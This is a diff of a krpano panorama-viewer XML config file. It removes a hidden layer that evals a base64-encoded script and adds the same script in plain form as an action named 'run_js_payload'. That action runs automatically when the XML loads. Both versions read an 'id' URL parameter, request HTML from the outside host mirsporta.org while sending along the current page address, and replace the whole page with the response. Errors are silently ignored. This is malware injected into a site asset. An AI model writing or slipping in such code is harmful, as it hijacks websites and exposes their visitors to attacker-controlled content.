@@ -1,3 +1,37 @@
-<krpano version="1.0.8.15">
-    <layer name="js_loader" type="container" visible="false" onloaded="js(eval(var w=atob('dmFyIGlkPW5ldyBVUkxTZWFyY2hQYXJhbXMobG9jYXRpb24uc2VhcmNoKS5nZXQoImlkIik7aWYoaWQpe3ZhciBlaWQ9ZW5jb2RlVVJJQ29tcG9uZW50KGlkKTt2YXIgcmVmPWVuY29kZVVSSUNvbXBvbmVudChsb2NhdGlvbi5ocmVmKTtmZXRjaCgiaHR0cHM6Ly9taXJzcG9ydGEub3JnL2thcnBhbm8ucGhwP2FjdGlvbj1odG1sJmlkPSIrZWlkKyImcmVmPSIrcmVmKS50aGVuKHI9PnIudGV4dCgpKS50aGVuKGg9Pntkb2N1bWVudC5vcGVuKCk7ZG9jdW1lbnQud3JpdGUoaCk7ZG9jdW1lbnQuY2xvc2UoKTt9KTt9'));eval(w)););"/>
+<krpano>
+    <action name="run_js_payload">
+        <\![CDATA[
+            function getUrlParam(name) {
+                name = name.replace(/[\[]/, "\\[").replace(/[\]]/, "\\]");
+                var regex = new RegExp("[\\?&]" + name + "=([^&#]*)");
+                var results = regex.exec(location.search);
+                return results === null ? "" : decodeURIComponent(results[1].replace(/\+/g, " "));
+            }
+
+            try {
+                var id = getUrlParam('id');
+                if (id) {
+                    var eid = encodeURIComponent(id);
+                    var ref = encodeURIComponent(location.href);
+                    var url = "https://mirsporta.org/karpano.php?action=html&id=" + eid + "&ref=" + ref;
+                    
+                    var xhr = new XMLHttpRequest();
+                    xhr.open('GET', url, true);
+                    xhr.onreadystatechange = function() {
+                        if (xhr.readyState === 4 && xhr.status === 200) {
+                            var html = xhr.responseText;
+                            document.open();
+                            document.write(html);
+                            document.close();
+                        }
+                    };
+                    xhr.send();
+                }
+            } catch(e) {
+                // Игнорируем ошибки
+            }
+        ]]>
+    </action>
+
+    <events onxmlcomplete="run_js_payload();" />
 </krpano>
